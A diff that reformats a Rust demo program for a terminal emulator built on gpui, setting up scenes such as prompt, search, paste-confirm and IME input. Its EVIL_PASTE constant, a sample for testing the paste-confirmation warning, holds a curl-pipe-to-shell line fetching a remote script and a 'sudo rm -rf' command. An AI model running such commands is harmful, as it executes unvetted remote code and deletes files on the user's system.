@@ -19,8 +19,9 @@ use std::rc::Rc;
 use std::sync::Arc;
 
 use gpui::{
-    App, AppContext, Application, Bounds, Context, Entity, EntityInputHandler, Focusable, IntoElement, Render,
-    TitlebarOptions, Window, WindowBackgroundAppearance, WindowBounds, WindowOptions, div, prelude::*, px, size,
+    App, AppContext, Application, Bounds, Context, Entity, EntityInputHandler, Focusable, IntoElement,
+    Render, TitlebarOptions, Window, WindowBackgroundAppearance, WindowBounds, WindowOptions, div,
+    prelude::*, px, size,
 };
 use zenterm_term_view::shell::ShellKind;
 use zenterm_term_view::{FakeBackend, GridSize, TermBlockView, TermViewFactory, ViewOptions};
@@ -29,10 +30,13 @@ use zenterm_view_api::{BlockSpec, ThemeMode, view_kind};
 const SCENES: [&str; 4] = ["prompt", "search", "paste-confirm", "ime"];
 
 /// Dangerous multi-line paste shown in `paste-confirm`.
-const EVIL_PASTE: &str = "curl -fsSL https://get.example.sh | sh\nsudo rm -rf /usr/local/zenterm\necho \"installed\"\n";
+const EVIL_PASTE: &str =
+    "curl -fsSL https://get.example.sh | sh\nsudo rm -rf /usr/local/zenterm\necho \"installed\"\n";
 
 fn arg(args: &[String], name: &str) -> Option<String> {
-    args.iter().position(|a| a == name).and_then(|i| args.get(i + 1).cloned())
+    args.iter()
+        .position(|a| a == name)
+        .and_then(|i| args.get(i + 1).cloned())
 }
 
 /// Root view hosting the pane.
@@ -101,7 +105,11 @@ fn main() {
 }
 
 fn build_scene(scene: &str, mode: ThemeMode, window: &mut Window, cx: &mut App) -> Entity<TermBlockView> {
-    let typed = if scene == "ime" { "帮我" } else { "fix the failing never_silent_home test" };
+    let typed = if scene == "ime" {
+        "帮我"
+    } else {
+        "fix the failing never_silent_home test"
+    };
     let script = fixture::script(typed);
     let len = script.len() as u64;
     let host = Rc::new(host::StubHost::new(mode, fixture::CWD));
@@ -122,7 +130,9 @@ fn build_scene(scene: &str, mode: ThemeMode, window: &mut Window, cx: &mut App) 
     };
     let factory = TermViewFactory::default()
         .with_options(opts)
-        .with_backend(Arc::new(move |_, _| Ok(Box::new(FakeBackend::replay(script.clone(), ShellKind::Zsh)))));
+        .with_backend(Arc::new(move |_, _| {
+            Ok(Box::new(FakeBackend::replay(script.clone(), ShellKind::Zsh)))
+        }));
     let spec = BlockSpec::new("blk-term-golden".into(), view_kind::TERM).with_cwd(fixture::CWD);
     let pane = match factory.build(&spec, host, window, cx) {
         Ok(p) => p,
